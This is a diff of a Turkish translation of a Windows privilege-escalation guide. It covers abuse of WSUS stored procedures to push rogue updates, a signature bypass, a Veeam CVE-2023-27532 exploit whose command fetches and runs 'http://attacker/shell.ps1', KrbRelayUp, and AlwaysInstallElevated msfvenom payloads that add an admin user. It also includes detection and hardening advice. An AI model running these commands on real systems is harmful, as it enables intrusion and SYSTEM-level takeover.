+Bu, HTTP WSUS bağlantısının araya girerek yakalanmasından farklı bir güven sınırı ihlalidir: ön koşul, özel bir güncelleme yayımlamak ve onaylamak için **`SUSDB` WSUS veritabanındaki saklı yordamları** kullanmaya yetecek erişime sahip olmaktır. Uygulanabilir giriş yollarından biri, yukarı akıştaki bir WSUS bilgisayar hesabını `SUSDB`'yi barındıran ayrı bir MSSQL sunucusuna aktarmaktır; tam ön koşul dağıtıma bağlıdır, bu nedenle SQL yöneticisi haklarınız olduğunu varsaymak yerine önce `EXECUTE` izinlerini listeleyin.<sup>[[38]](#references)[[39]](#references)</sup>
 
-WSUS istemci kimlik doğrulamasını HTTP/8530'dan LDAP, SMB veya AD CS'ye relay eden ayrı saldırı yolu için bkz. [NTLM relay için WSUS HTTP'yi kötüye kullanma](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8).
+WSUS istemci kimlik doğrulamasını HTTP/8530 üzerinden LDAP, SMB veya AD CS'ye aktaran ayrı saldırı yolu için [NTLM aktarımı için WSUS HTTP'den yararlanma](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8) bölümüne bakın.
 
-#### Harici veritabanı relay'ini ve procedure izinlerini doğrulama
+#### <span class="translation-source-anchor" id="confirm-the-external-database-relay-and-procedure-rights"></span>Harici veritabanı aktarımını ve yordam izinlerini doğrulayın
 
-WSUS'un harici bir SQL Server kullandığı dağıtımlarda önce WSUS sunucusu hesabının veritabanında kimlik doğrulaması yapıp yapamadığını ve NTLM relay'in bu dinleyiciye ulaşıp ulaşmadığını kontrol edin. Sunucunun SQL rolü, tablolara doğrudan yazma izni olmasa bile güncelleme yayımlama procedure'lerini kullanma yetkisi sağlayabilir; `SUSDB` üzerinde başarısız bir `UPDATE` işlemi, yayımlamanın engellendiğini göstermez. Özel bir güncelleme oluşturmaya çalışmadan önce yetkili bir SQL oturumunda etkin kimliği, rol üyeliğini ve procedure izinlerini inceleyin.<sup>[[38]](#references)</sup>
+WSUS'un harici bir SQL Server kullandığı dağıtımlarda öncelikle WSUS sunucusu hesabının veritabanında kimlik doğrulaması yapıp yapamadığını ve NTLM aktarımının bu dinleyiciye ulaşıp ulaşmadığını kontrol edin. Sunucunun SQL rolü, doğrudan tablo yazma işlemleri engellense bile güncelleme yayımlama yordamlarını kullanıma açabilir; `UPDATE` işleminin `SUSDB` üzerinde başarısız olması, yayımlamanın engellendiğini kanıtlamaz. Özel bir güncelleme denemeden önce yetkili bir SQL oturumunda etkin kimliği, rol üyeliğini ve yordam izinlerini inceleyin.<sup>[[38]](#references)</sup>
 
 ```sql
 USE SUSDB;
@@ -301,21 +301,21 @@ SELECT * FROM sys.fn_my_permissions('dbo.spSetBatchURL', 'OBJECT');
 SELECT * FROM sys.fn_my_permissions('dbo.spDeployUpdate', 'OBJECT');
 ```
 
-Canlı prosedür tanımları ve kurulu `SoftwareDistributionPackage.xsd`, geçerli güncelleme meta verilerini yeniden oluştururken kullanışlıdır. Hem bundle üst öğesi hem de payload alt öğesi `UpdateIdentity` (fragment type `1`), `LocalizedProperties` (`4`) ve `ExtendedProperties` (`2`) gerektirir; her `spImportUpdate` çağrısının döndürdüğü yerel revizyon kimliğini kaydedin ve bundle ilişkisini, özetleri, boyutu, içerik URL'sini ve revizyonu tutarlı tutun. Bu, durum bilgisi tutan bir yayımlama iş akışıdır; bu nedenle başarılı tek bir stored procedure çağrısı, istemci tarafında yürütmenin gerçekleştiğini kanıtlamaz.<sup>[[38]](#references)</sup>
+Geçerli güncelleme meta verilerini yeniden oluştururken canlı yordam tanımları ve kurulu `SoftwareDistributionPackage.xsd` dosyası işe yarar. Bir paket üst öğesi ve yük verisi alt öğesinin her biri `UpdateIdentity` (parça türü `1`), `LocalizedProperties` (`4`) ve `ExtendedProperties` (`2`) gerektirir; her `spImportUpdate` çağrısının döndürdüğü yerel revizyon kimliğini kaydedin ve paket ilişkisini, özet değerlerini, boyutu, içerik URL'sini ve revizyonu tutarlı tutun. Bu, durum bilgisi tutan bir yayımlama iş akışıdır; dolayısıyla depolanmış bir yordam çağrısının başarılı olması, istemci tarafında yürütmenin kanıtı değildir.<sup>[[38]](#references)</sup>
 
-#### Güncellemeyi oluşturun, hedefleyin ve onaylayın
+#### <span class="translation-source-anchor" id="build-target-and-approve-the-update"></span>Güncellemeyi oluşturun, hedefleyin ve onaylayın
 
-Özel güncelleme iş akışı, kısıtlı bir yayımlama API'si olarak meşru WSUS prosedürlerini kullanır. Önemli durum geçişleri şunlardır:<sup>[[38]](#references)</sup>
+Özel güncelleme iş akışı, kısıtlı bir yayımlama API'si olarak meşru WSUS yordamlarını kullanır. Önemli durum geçişleri şunlardır:<sup>[[38]](#references)</sup>
 
-| Aşama | İlgili stored procedure'ler |
+| Aşama | İlgili depolanmış yordamlar |
 | --- | --- |
-| Güncelleme meta verilerini içe aktarma | `spImportUpdate` |
-| Önkoşul, yerelleştirilmiş ve genişletilmiş XML parçalarını depolama | `spSaveXMLFragment` |
-| İçerik özetini saldırganın kontrolündeki URL ile ilişkilendirme | `spSetBatchURL` |
-| Bir bilgisayar grubunu listeleme/oluşturma ve istemciyi gruba ekleme | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
-| Bu grup için yüklemeyi onaylama | `@actionID = 0` ve `@isAssigned = 1` ile `spDeployUpdate` |
+| Güncelleme meta verilerini içe aktar | `spImportUpdate` |
+| Ön koşul, yerelleştirilmiş ve genişletilmiş XML parçalarını depola | `spSaveXMLFragment` |
+| İçerik özetini saldırganın denetimindeki URL ile ilişkilendir | `spSetBatchURL` |
+| Bir bilgisayar grubunu listele/oluştur ve istemciyi ekle | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
+| Bu grup için kurulumu onayla | `spDeployUpdate`; `@actionID = 0` ve `@isAssigned = 1` ile |
 
-Dosya adı, özetler, boyut ve `CommandLineInstallation` işleyicisi içe aktarılan meta veriler ve parçalar arasında birbiriyle uyumlu olmalıdır. İçerik URL'sini ve hedef grubunu atadıktan sonra son onay aşağıdakine benzer; örnek GUID'leri yeniden kullanmak yerine yeni güncelleme, grup ve dağıtım tanımlayıcıları kullanın.<sup>[[38]](#references)[[39]](#references)</sup>
+Dosya adı, özetler, boyut ve `CommandLineInstallation` işleyicisi, içe aktarılan meta veriler/parçalar arasında birbiriyle uyumlu olmalıdır. İçerik URL'sini ve hedef grubu atadıktan sonra son onay aşağıdakine benzer; örnek GUID'leri yeniden kullanmak yerine yeni güncelleme, grup ve dağıtım tanımlayıcıları kullanın.<sup>[[38]](#references)[[39]](#references)</sup>
 
 ```sql
 EXEC spDeployUpdate
@@ -325,9 +325,9 @@ EXEC spDeployUpdate
   @adminName = 'Administrator';
 ```
 
-#### Extension-driven signature bypass
+#### <span class="translation-source-anchor" id="extension-driven-signature-bypass"></span>Uzantı kaynaklı imza atlatma
 
-WSUS normalde imzasız rastgele yürütülebilir içeriği reddeder. Ancak `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll` dosyasındaki .NET `VerifyFile` yolu, verilen dosya adı `.txt` veya `.esd` ile bittiğinde sertifika denetimi bayrağını false olarak ayarlar; böylece baytların metin veya geçerli bir ESD imajı olduğunu önceden doğrulamadan `CheckCertificateSignature` atlanır. Bu nedenle, örneğin `payload.exe.txt` olarak adlandırılmış değiştirilmemiş bir PE, içerik doğrulamasından geçebilir ve daha sonra güncellemenin komut satırı yükleme işleyicisi tarafından başlatılabilir. Bu, imza sahteciliği değil, bir policy/type-confusion hatasıdır.<sup>[[39]](#references)</sup>
+WSUS normalde imzasız, rastgele yürütülebilir içeriği reddeder. Ancak `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll` .NET `VerifyFile` yolu, sağlanan dosya adı `.txt` veya `.esd` ile bittiğinde sertifika denetimi bayrağını false olarak ayarlar; `CheckCertificateSignature`, baytların metin veya geçerli bir ESD görüntüsü olduğu önceden kanıtlanmadan atlanır. Bu nedenle, örneğin `payload.exe.txt` adlı değiştirilmemiş bir PE, içerik doğrulamasından geçebilir ve daha sonra güncellemenin komut satırı kurulum işleyicisi tarafından başlatılabilir. Bu, imza sahteciliği değil, bir ilke/tür karışıklığı hatasıdır.<sup>[[39]](#references)</sup>
 
 ```csharp
 bool checkSignature = true;
@@ -337,11 +337,11 @@ if (checkSignature)
     CheckCertificateSignature(/* downloaded file */);
 ```
 
-#### BITS uyumlu staging ve otomasyon
+#### <span class="translation-source-anchor" id="bits-compatible-staging-and-automation"></span>BITS uyumlu hazırlama ve otomasyon
 
-`spDeployUpdate` çağrıldığında WSUS, kayıtlı içeriği getirir. Kaynağın BITS'in HTTP beklentilerini karşılaması gerekir: erişilebilir bir URL tek başına yeterli değildir; çünkü aktarım başlangıçta `HEAD`/`GET` akışını ve byte-range isteklerini kullanır. Range desteği olmayan bir sunucu, BITS'in Range protocol header gerektirdiğini belirten WSUS senkronizasyon `EventId=364` hatasına neden olur.<sup>[[39]](#references)</sup>
+`spDeployUpdate` çağrısı WSUS'un kaydedilen içeriği getirmesini sağlar. Kaynağın BITS'in HTTP beklentilerini karşılaması gerekir: erişilebilir bir URL tek başına yeterli değildir; çünkü aktarımda başlangıçta `HEAD`/`GET` akışı ve bayt aralığı istekleri kullanılır. Range desteği olmayan bir sunucu, BITS'in Range protokol başlığını gerektirdiğini belirten WSUS eşitleme `EventId=364` olayını üretir.<sup>[[39]](#references)</sup>
 
-Araştırma PoC'si [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious), import/fragment/URL/group/deployment zinciri için gereken SQL'i oluşturur, bunu çalıştırmak üzere değiştirilmiş bir MSSQL client içerir ve içerik staging'i için `BitsWebServer.py` sunar. Yetkili bir laboratuvarda kullanılabilecek minimal komut şöyledir:<sup>[[40]](#references)</sup>
+Araştırma amaçlı PoC [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious), içe aktarma/parça/URL/grup/dağıtım zinciri için gereken SQL'i oluşturur, bu SQL'i çalıştırmaya yönelik değiştirilmiş bir MSSQL istemcisi içerir ve içerik hazırlama için `BitsWebServer.py` dosyasını sunar. Yetkili bir laboratuvarda kullanılabilecek asgari komut şöyledir:<sup>[[40]](#references)</sup>
 
 ```bash
 python3 NotWSUSpicious.py \
@@ -355,126 +355,126 @@ python3 NotWSUSpicious.py \
 python3 BitsWebServer.py
 ```
 
-#### Gözetimsiz yürütme ve yeniden deneme yoluyla kalıcılık
+#### <span class="translation-source-anchor" id="unattended-execution-and-retry-persistence"></span>Etkileşimsiz yürütme ve yeniden deneme yoluyla kalıcılık
 
-İstemci tarafındaki etkileşim ilkelere bağlıdır. `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates` ayarındaki `4 - Auto download and schedule install` seçeneği, onaylanmış bir güncellemenin kullanıcı tarafından elle seçilmeden indirilip yapılandırılan zamanlamaya göre yüklenmesini sağlar. Testlerde, güncellemesi başarısız/tamamlanmamış durumda kalan bir payload, callback süreci sonlandıktan hemen sonra yeniden sunuldu; bu nedenle yeniden deneme davranışı tekrarlanan bir yürütme kalıcılığına dönüşebilir. İstemcide güncelleme başarısız durumu görülebildiğinden bu yöntem gürültülüdür.<sup>[[39]](#references)</sup>
+İstemci tarafındaki etkileşim ilkeye bağlıdır. `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates`, `4 - Auto download and schedule install` seçeneği, onaylanmış bir güncellemenin, kullanıcı tarafından elle seçilmesine gerek kalmadan yapılandırılmış zamanlamaya göre indirilip yüklenmesini sağlar. Testlerde, güncellemesi başarısız/tamamlanmamış durumda kalan bir yük, geri çağırma işlemi sona erdikten hemen sonra yeniden sunuldu; dolayısıyla yeniden deneme davranışı yinelenen yürütme yoluyla kalıcılığa dönüşebilir; istemci güncellemenin başarısız olduğunu gösterdiği için bu durum dikkat çeker.<sup>[[39]](#references)</sup>
 
-#### Tespit ve sıkılaştırma pivotları
+#### <span class="translation-source-anchor" id="detection-and-hardening-pivots"></span>Tespit ve güçlendirme odakları
 
-Bu zincirden yararlanılabilecek sunucu ve istemci tarafı pivotları:<sup>[[39]](#references)</sup>
+Bu zincirde sunucu ve istemci tarafında incelenebilecek yararlı noktalar şunlardır:<sup>[[39]](#references)</sup>
 
-- `SUSDB` üzerinde `spCreateTargetGroup`, `spSetBatchURL` ve `spDeployUpdate` çalıştırılmasını denetleyin; yeni hedefleme gruplarını, harici içerik kaynaklarını, `.txt`/`.esd` güncelleme payload'larını ve beklenmeyen kullanıcılar (özellikle bilgisayar hesabı olmayanlar) tarafından yapılan dağıtımları inceleyin.
-- `C:\Program Files\Update Services\LogFiles` içinde `ContentSyncAgent`, `FileVerified`, yanlış yazılmış `FileVerficationFailed` ve `EventId=364` kayıtlarını inceleyin; doğrulamayı uzantı ve içerik imzasıyla ilişkilendirin, yalnızca dosya uzantısına güvenmeyin.
-- Windows Update'in tekrar tekrar başarısız olup yeniden denenmesini ve `.txt` veya `.esd` adlı içerikten kaynaklanan PE yürütmesini ya da beklenmeyen alt süreç/ağ etkinliğini araştırın.
-- Desteklenen durumlarda veritabanı hizmetinde Kimlik Doğrulaması için Genişletilmiş Koruma'yı zorunlu kılın ve veritabanı ağı erişimini WSUS sunucusu ile yetkili yönetim sistemleriyle kısıtlayın. Özel güncelleme yordamları üzerindeki `EXECUTE` izinlerini en aza indirin ve denetleyin.
+- `SUSDB` üzerinde `spCreateTargetGroup`, `spSetBatchURL` ve `spDeployUpdate` yürütmelerini denetleyin; yeni hedefleme gruplarını, harici içerik kaynaklarını, `.txt`/`.esd` güncelleme yüklerini ve beklenmeyen hesaplar (özellikle bilgisayar hesabı olmayanlar) tarafından yapılan dağıtımları inceleyin.
+- `C:\Program Files\Update Services\LogFiles` konumunda `ContentSyncAgent`, `FileVerified`, yanlış yazılmış `FileVerficationFailed` ve `EventId=364` kayıtlarını inceleyin; doğrulamayı uzantı ve içeriğin sihirli baytlarıyla ilişkilendirin, yalnızca son eke güvenmeyin.
+- Tekrarlayan Windows Update başarısızlıklarını/yeniden denemelerini ve `.txt` ya da `.esd` adlı içeriklerden kaynaklanan PE yürütmelerini veya beklenmeyen alt süreç/ağ etkinliklerini arayın.
+- Desteklendiği yerlerde veritabanı hizmetinde Kimlik Doğrulaması için Genişletilmiş Korumayı zorunlu kılın ve veritabanına ağ erişimini WSUS sunucusu ile yetkili yönetim sistemleriyle sınırlandırın. Özel güncelleme yordamları üzerindeki `EXECUTE` haklarını en aza indirin ve denetleyin.
 
-## Üçüncü Taraf Otomatik Güncelleyiciler ve Agent IPC (yerel privesc)
+## <span class="translation-source-anchor" id="third-party-auto-updaters-and-agent-ipc-local-privesc"></span>Üçüncü Taraf Otomatik Güncelleyicileri ve Aracı IPC'si (yerel ayrıcalık yükseltme)
 
-Birçok kurumsal agent, localhost IPC yüzeyi ve ayrıcalıklı bir güncelleme kanalı sunar. Kayıt işlemi saldırganın sunucusuna yönlendirilebiliyorsa ve güncelleyici sahte bir root CA'ya veya zayıf imzalayan denetimlerine güveniyorsa, yerel bir kullanıcı SYSTEM hizmetinin yükleyeceği kötü amaçlı bir MSI iletebilir. Genelleştirilmiş tekniğe (Netskope stAgentSvc zincirine dayalı – CVE-2025-0309) buradan bakın:
+Birçok kurumsal aracı, localhost üzerinde bir IPC arayüzü ve ayrıcalıklı bir güncelleme kanalı sunar. Kayıt işlemi bir saldırganın sunucusuna yönlendirilebiliyorsa ve güncelleyici sahte bir kök CA'ya ya da zayıf imzalayan denetimlerine güveniyorsa, yerel bir kullanıcı SYSTEM hizmetinin yükleyeceği kötü amaçlı bir MSI gönderebilir. Genelleştirilmiş bir tekniği (Netskope stAgentSvc zincirini temel alan – CVE-2025-0309) burada görün:
 
 
 {{#ref}}
 abusing-auto-updaters-and-ipc.md
 {{#endref}}
 
-## Veeam Backup & Replication CVE-2023-27532 (TCP 9401 üzerinden SYSTEM)
+## <span class="translation-source-anchor" id="veeam-backup--replication-cve-2023-27532-system-via-tcp-9401"></span>Veeam Backup & Replication CVE-2023-27532 (TCP 9401 üzerinden SYSTEM)
 
-Sürüme özgü ilk açıklama ve keşif notu şöyleydi:
+Sürüme özgü özgün açıklama ve keşif notu şöyleydi:
 
-Veeam B&R < `11.0.1.1261`, saldırganın kontrolündeki mesajları işleyen ve **NT AUTHORITY\SYSTEM** olarak rastgele komutlar çalıştırılmasına olanak tanıyan bir localhost hizmetini **TCP/9401** üzerinde sunar.<sup>[[12]](#references)</sup>
+Veeam B&R < `11.0.1.1261`, saldırganın denetimindeki iletileri işleyen ve **TCP/9401** üzerinden localhost'ta bir hizmet sunar; bu, **NT AUTHORITY\SYSTEM** olarak rastgele komutlar çalıştırılmasına olanak tanır.<sup>[[12]](#references)</sup>
 
-- **Recon**: dinleyiciyi ve sürümü doğrulayın; örneğin `netstat -ano | findstr 9401` ve `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` komutlarını kullanın.
+- **Keşif**: örneğin `netstat -ano | findstr 9401` ve `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` ile dinleyiciyi ve sürümü doğrulayın.
 
-Veeam Backup & Replication ve Cloud Connect, varsayılan olarak **TCP/9401** üzerinde çalışan bir çekirdek yedekleme hizmeti kullanır. [Veeam'in duyurusu](https://www.veeam.com/kb4424), yedekleme ağı sınırları içinde şifrelenmiş yapılandırma veritabanı kimlik bilgilerinin kimlik doğrulaması olmadan açığa çıkmasını açıklar; ayrı bir herkese açık PoC ise **NT AUTHORITY\SYSTEM** olarak komut yürütme yolunu gösterir.<sup>[[12]](#references)</sup> Hizmet localhost dışındaki adreslere de bağlanabilir; bu nedenle gerçek adresini ve PID'sini kontrol edin.
+Veeam Backup & Replication ve Cloud Connect, varsayılan olarak **TCP/9401 üzerinde** çalışan temel bir yedekleme hizmeti kullanır. [Veeam'in duyurusu](https://www.veeam.com/kb4424), yedekleme ağı sınırları içinde şifrelenmiş yapılandırma veritabanı kimlik bilgilerinin kimlik doğrulaması olmadan ifşa edilmesini açıklar; ayrı bir herkese açık PoC, **NT AUTHORITY\SYSTEM** olarak komut çalıştırma yolunu gösterir.<sup>[[12]](#references)</sup> Hizmet localhost dışındaki adreslere de bağlanabilir; bu nedenle gerçek adresini ve PID'sini kontrol edin.
 
-- **Recon**: TCP/9401'in `Veeam.Backup.Service.exe` sürecine ait olduğunu doğrulayın, ardından yüklenen ürünü ve yama meta verilerini inceleyin. `netstat -ano | findstr 9401` ve `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` ipucu verir, ancak yama durumunu eksiksiz doğrulamaz.
-- **Sabitlenen sürüm sınırları**: Veeam, **11a build 11.0.1.1261 P20230227** ve **12 build 12.0.0.1420 P20230223** sürümlerini ilk düzeltilmiş sürümler olarak listeler; önceki sürümler etkilenir. Dört bileşenli bir dosya sürümü, aynı build numaralarındaki yamalanmamış temel build ile daha sonraki bir yamayı tek başına ayırt edemez. Sınır build'ini düzeltilmiş kabul etmeden önce yama tanımlayıcısını [üreticinin build geçmişinden](https://www.veeam.com/kb2680) doğrulayın.
-- **Exploit**: `VeeamHax.exe` gibi bir PoC'yi gereken Veeam DLL'leriyle birlikte aynı dizine yerleştirin, ardından yerel soket üzerinden SYSTEM payload'ını tetikleyin:
+- **Keşif**: TCP/9401'in `Veeam.Backup.Service.exe` işlemine ait olduğunu doğrulayın, ardından yüklü ürünü ve yama meta verilerini inceleyin. `netstat -ano | findstr 9401` ve `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` ipucu verir ancak yama durumunu tam olarak doğrulamaz.
+- **Düzeltilmiş sürüm eşikleri**: Veeam, ilk düzeltilmiş sürümler olarak **11a build 11.0.1.1261 P20230227** ve **12 build 12.0.0.1420 P20230223** sürümlerini listeler; daha önceki sürümler etkilenir. Yalnızca dört parçalı bir dosya sürümü, yamalanmamış temel derlemeyi aynı derleme numaralarındaki daha sonraki bir yamadan ayırt edemez. Sınır derlemesini düzeltilmiş olarak nitelendirmeden önce yama tanımlayıcısını [satıcının derleme geçmişinden](https://www.veeam.com/kb2680) doğrulayın.
+- **İstismar**: `VeeamHax.exe` gibi bir PoC'yi gerekli Veeam DLL'leriyle aynı dizine yerleştirin, ardından yerel soket üzerinden bir SYSTEM yükünü tetikleyin:
 
 ```powershell
 .\VeeamHax.exe --cmd "powershell -ep bypass -c \"iex(iwr http://attacker/shell.ps1 -usebasicparsing)\""
 ```
 
-Hizmet komutu SYSTEM olarak yürütür.
+Hizmet komutu SYSTEM olarak çalıştırır.
 
-Alıntılanan PoC, ek önkoşullar sağlandığında komutun SYSTEM olarak yürütülebildiğini gösterir; satıcının güvenlik duyurusu kimlik bilgisi ifşası sorununu açıklar.
+Atıfta bulunulan PoC, ek önkoşullar sağlandığında SYSTEM olarak komut çalıştırılabildiğini gösterir; satıcının duyurusu ise kimlik bilgilerini ifşa etme sorununu açıklar.
 
 ## KrbRelayUp
 
-Varsayılan ortamın ilk açıklaması şöyleydi:
+Varsayılan ortamla ilgili özgün açıklama şöyleydi:
 
-Belirli koşullar altında Windows **domain** ortamlarında bir **local privilege escalation** güvenlik açığı bulunur. Bu koşullar arasında **LDAP signing'in zorunlu kılınmadığı**, kullanıcıların **Resource-Based Constrained Delegation (RBCD)** yapılandırmalarına izin veren self-rights izinlerine sahip olduğu ve kullanıcıların domain içinde bilgisayar oluşturabildiği ortamlar yer alır. Bu **gereksinimlerin** **varsayılan ayarlarla** karşılandığını belirtmek önemlidir.
+Belirli koşullar altında Windows **etki alanı** ortamlarında bir **yerel ayrıcalık yükseltme** güvenlik açığı bulunur. Bu koşullar arasında **LDAP imzalamanın zorunlu kılınmadığı,** kullanıcıların **Kaynak Tabanlı Kısıtlı Yetkilendirme (RBCD)** yapılandırmalarına olanak veren kendi kendine izinlere sahip olduğu ve kullanıcıların etki alanında bilgisayar oluşturabildiği ortamlar yer alır. Bu **gereksinimlerin** **varsayılan ayarlar** kullanılarak karşılandığını belirtmek önemlidir.
 
-Yerel bir Kerberos relay, uygun bir COM server kimlik doğruladığında ve relay edilen principal hedef nesne üzerinde yetkilere sahip olduğunda, düşük ayrıcalıklı bir oturum açma bağlamından ayrıcalıklı bir dizin yazma işlemine geçiş sağlayabilir. [KrbRelay belgeleri](https://github.com/cube0x0/KrbRelay) hem RBCD hem de `msDS-KeyCredentialLink` (shadow-credential) LDAP yazma işlemlerini açıklar; KrbRelayUp bu yollardan bazılarını otomatikleştirir. Bir RBCD zinciri, geçerli delegation ve hedef nesne izinleri gerektirirken shadow-credential zinciri key-credential yazma izinleri ve sertifika kimlik doğrulama yolunu destekleyen bir KDC gerektirir. Bu yollardan hiçbiri yalnızca domain üyeliğiyle mümkün olmaz.
+Uygun bir COM sunucusu kimlik doğrulaması yaptığında ve aktarılan asıl kimliğin hedef nesne üzerinde hakları olduğunda, yerel bir Kerberos aktarımı düşük ayrıcalıklı oturum açma işleminden ayrıcalıklı bir dizin yazma işlemine geçebilir. [KrbRelay belgeleri](https://github.com/cube0x0/KrbRelay) hem RBCD hem de `msDS-KeyCredentialLink` (gölge kimlik bilgisi) LDAP yazma işlemlerini açıklar; KrbRelayUp bu yolların bazılarını otomatikleştirir. RBCD zinciri, geçerli yetkilendirme ve hedef nesne haklarını gerektirirken gölge kimlik bilgisi zinciri, anahtar kimlik bilgisi yazma haklarını ve sertifika kimlik doğrulama yolunu destekleyen bir KDC'yi gerektirir. Bu yollardan hiçbiri yalnızca etki alanı üyeliğinden kaynaklanmaz.
 
-Gerçek DC'nin [LDAP signing](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) ve [LDAPS channel-binding](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding) ilkelerini, relay edilen kimliğin nesne ACL'sini ve seçilen COM sınıfının kimlik doğrulama ve impersonation seviyelerini kontrol edin. Çağrıyı yapanın oturum açma türü ve kimlik bilgisi bağlamı önemlidir: Bir WinRM oturumu, etkileşimli oturumdan veya yeni kimlik bilgileriyle açılmış bir oturumdan farklı davranabilir. Güvenlik duvarı/OXID yönlendirmesi ve kurulu güncellemeler de sonucu değiştirebilir. İzin veren bir ilkeyi veya eşleşen bir ACL'yi incelemeye değer bir durum olarak değerlendirin; pasif numaralandırma COM coercion, relay kimlik doğrulaması veya dizine yazma işlemlerini tetiklememelidir. Bir makine hesabının shadow credential'ı makine bileti sağlayabilir; bu da ancak hesabın gerekli dizin çoğaltma izinlerine sahip olması durumunda ayrı bir DCSync yoluna imkân tanır.
+Gerçek DC'nin [LDAP imzalama](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) ve [LDAPS kanal bağlama](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding) ilkelerini, aktarılan kimliğin nesne ACL'sini ve seçilen COM sınıfının kimlik doğrulama ve kimliğe bürünme düzeylerini kontrol edin. Arayanın oturum açma türü ve kimlik bilgisi bağlamı önemlidir: WinRM oturumu, etkileşimli oturum açma veya yeni kimlik bilgileriyle oturum açmadan farklı davranabilir. Güvenlik duvarı/OXID yönlendirmesi ve yüklenen güncellemeler de sonucu değiştirebilir. İzin veren bir ilkeyi veya eşleşen bir ACL'yi incelenmesi gereken bir aday olarak değerlendirin; pasif numaralandırma COM zorlamasını, kimlik doğrulama aktarımını veya dizine yazmayı tetiklememelidir. Bir makine hesabının gölge kimlik bilgisi, makine biletiyle sonuçlanabilir ve yalnızca bu hesap gerekli dizin çoğaltma haklarına sahipse ayrı bir DCSync yoluna yol açabilir.
 
-[**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp) adresinde **exploit'i bulun**
+**istismarı şurada** bulun: [**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp)
 
-Saldırı akışı hakkında daha fazla bilgi için [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup> adresini inceleyin.
+Saldırı akışı hakkında daha fazla bilgi için [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup> sayfasına göz atın
 
 ## AlwaysInstallElevated
 
-Bu 2 kayıt defteri girdisi **etkinse** (değerleri **0x1** ise), herhangi bir ayrıcalık düzeyindeki kullanıcılar `*.msi` dosyalarını NT AUTHORITY\\**SYSTEM** olarak **yükleyebilir** (yürütebilir).
+**Bu** iki kayıt defteri girdisi **etkinse** (değer **0x1** ise), her türlü ayrıcalığa sahip kullanıcılar **yükleyebilir** NT AUTHORITY\\**SYSTEM** olarak `*.msi` dosyalarını (çalıştırabilir).
 
 ```bash
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 ```
 
-### Metasploit payloads
+### <span class="translation-source-anchor" id="metasploit-payloads"></span>Metasploit yükleri
 
 ```bash
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi-nouac -o alwe.msi #No uac format
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi -o alwe.msi #Using the msiexec the uac won't be prompted
 ```
 
-Bir meterpreter oturumunuz varsa bu tekniği **`exploit/windows/local/always_install_elevated`** modülünü kullanarak otomatikleştirebilirsiniz.
+Bir Meterpreter oturumunuz varsa bu tekniği **`exploit/windows/local/always_install_elevated`** modülünü kullanarak otomatikleştirebilirsiniz.
 
 ### PowerUP
 
-Mevcut dizinde ayrıcalıkları yükseltmek için bir Windows MSI binary'si oluşturmak üzere power-up'taki `Write-UserAddMSI` komutunu kullanın. Bu script, kullanıcı/grup ekleme istemi gösteren önceden derlenmiş bir MSI installer yazar (bu nedenle GIU erişiminiz olması gerekir):
+Ayrıcalıkları yükseltmek için geçerli dizinde bir Windows MSI ikili dosyası oluşturmak üzere PowerUp'taki `Write-UserAddMSI` komutunu kullanın. Bu betik, kullanıcı/grup ekleme istemi gösteren önceden derlenmiş bir MSI yükleyicisi oluşturur (bu nedenle GUI erişimine ihtiyacınız olacaktır):
 
 ```
 Write-UserAddMSI
 ```
 
-Oluşturulan binary'yi çalıştırarak ayrıcalıkları yükseltmeniz yeterli.
+Ayrıcalıkları yükseltmek için oluşturulan ikili dosyayı çalıştırmanız yeterlidir.
 
-### MSI Wrapper
+### <span class="translation-source-anchor" id="msi-wrapper"></span>MSI Sarmalayıcısı
 
-Bu araçları kullanarak MSI wrapper oluşturmayı öğrenmek için bu öğreticiyi okuyun. Yalnızca **command line** komutlarını **çalıştırmak** istiyorsanız "**.bat**" dosyasını da wrapper içine alabileceğinizi unutmayın.
